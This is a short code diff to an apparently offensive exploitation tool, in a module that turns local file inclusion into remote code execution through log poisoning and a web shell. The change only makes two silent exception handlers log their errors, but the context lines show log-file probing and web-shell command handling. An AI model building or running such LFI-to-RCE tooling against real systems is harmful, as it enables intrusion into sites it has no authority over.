@@ -69,7 +69,8 @@ class _LFIRCEExecutor(_ExecutorBase):
                     log_file = lf
                     _logger.info(f"[ChainExploitRunner] LFI: readable log found: {lf}")
                     break
-            except Exception:
+            except Exception as _swallowed:
+                _logger.debug("%s yutuldu: %r", "core.chain_reactor._exec_lfi._exec_lfi_to_rce", _swallowed)
                 continue
 
         if not log_file:
@@ -133,7 +134,8 @@ class _LFIRCEExecutor(_ExecutorBase):
                     resp = _session_ref.get(trigger_url, timeout=12)
                     ws_m = re.search(r"<WS>(.*?)</WS>", resp.text, re.DOTALL)
                     return ws_m.group(1).strip() if ws_m else resp.text[:500]
-                except Exception:
+                except Exception as _swallowed:
+                    _logger.debug("%s yutuldu: %r", "core.chain_reactor._exec_lfi._ws_inject", _swallowed)
                     return ""
 
             runner = WebShellCommandRunner(
